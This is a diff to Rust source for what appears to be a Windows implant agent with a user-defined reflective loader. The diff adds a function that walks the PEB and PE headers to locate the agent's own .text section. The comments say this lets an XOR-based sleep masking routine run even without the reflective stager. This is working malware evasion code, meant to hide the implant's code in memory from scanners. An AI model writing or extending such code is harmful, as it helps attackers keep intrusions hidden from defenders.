@@ -369,6 +369,39 @@ pub static TEXT_BASE: core::sync::atomic::AtomicU64 = core::sync::atomic::Atomic
 #[cfg(all(target_os = "windows", feature = "udrl"))]
 pub static TEXT_SIZE: core::sync::atomic::AtomicU64 = core::sync::atomic::AtomicU64::new(0);
 
+/// Populate TEXT_BASE/TEXT_SIZE from this process's own PE headers.
+/// Called at startup so text_xor_sleep() fires even when the agent runs
+/// directly rather than being loaded by an external reflect_pe() stager.
+#[cfg(all(target_os = "windows", target_arch = "x86_64", feature = "udrl"))]
+pub fn init_text_bounds() {
+    use core::sync::atomic::Ordering;
+    if TEXT_BASE.load(Ordering::Relaxed) != 0 { return; }
+    unsafe {
+        let peb: usize;
+        core::arch::asm!("mov {:r}, gs:[0x60]", out(reg) peb, options(nostack, nomem));
+        let base = *((peb + 0x10) as *const usize);
+        if base == 0 { return; }
+        let p = base as *const u8;
+        if *(p as *const u16) != 0x5A4D { return; }
+        let lfanew = *(p.add(0x3C) as *const u32) as usize;
+        if *(p.add(lfanew) as *const u32) != 0x00004550 { return; }
+        let fh = lfanew + 4;
+        let num_sec = *(p.add(fh + 2) as *const u16) as usize;
+        let opt_sz  = *(p.add(fh + 16) as *const u16) as usize;
+        let sh_base = fh + 20 + opt_sz;
+        for i in 0..num_sec {
+            let s = sh_base + i * 40;
+            if core::slice::from_raw_parts(p.add(s), 5) == b".text" {
+                let va = *(p.add(s + 12) as *const u32) as u64;
+                let vs = *(p.add(s + 16) as *const u32) as u64;
+                TEXT_BASE.store(base as u64 + va, Ordering::Relaxed);
+                TEXT_SIZE.store(vs, Ordering::Relaxed);
+                break;
+            }
+        }
+    }
+}
+
 // ── UDRL entry point ──────────────────────────────────────────────────────────
 
 /// Map a PE image into the current process without using the Windows loader.
